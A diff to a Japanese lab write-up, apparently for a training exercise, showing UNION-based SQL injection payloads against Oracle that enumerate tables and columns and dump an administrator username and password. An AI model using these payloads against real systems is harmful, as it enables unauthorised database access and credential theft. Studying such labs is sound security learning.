@@ -276,16 +276,34 @@ Oracleのデータベースに対して、管理者のIDとパスワードを取
 タプル数は2だった。
 ```
 'union+select+null,null+from+dual--+
-
-'union+select+table_name,null+from+all_tables--+ 
 ```
 
 ユーザー情報がありそうなテーブル名
 ```
+'union+select+table_name,null+from+all_tables--+ 
+
 USER$
 USERS_UEMNTX
 ```
 
+それぞれのテーブル名のカラムをチェックすると、
+```USERS_UEMNTX```テーブルのカラム名が重要そうだった。
+
+```
+'union+select+column_name,null+from+all_tab_columns+where+table_name='USERS_UEMNTX'--+
+
+USERNAME_DLCRUI
+PASSWORD_KUHMNR
+```
+
+それぞれのカラムを表示すると、管理者のID/PWが取得できた。
+ログインしたらクリアとなった。
+```
+'union+select+USERNAME_DLCRUI,PASSWORD_KUHMNR+from+USERS_UEMNTX--+
+
+administrator
+dh22inzfycvwdj12ze45
+```
 
 
 
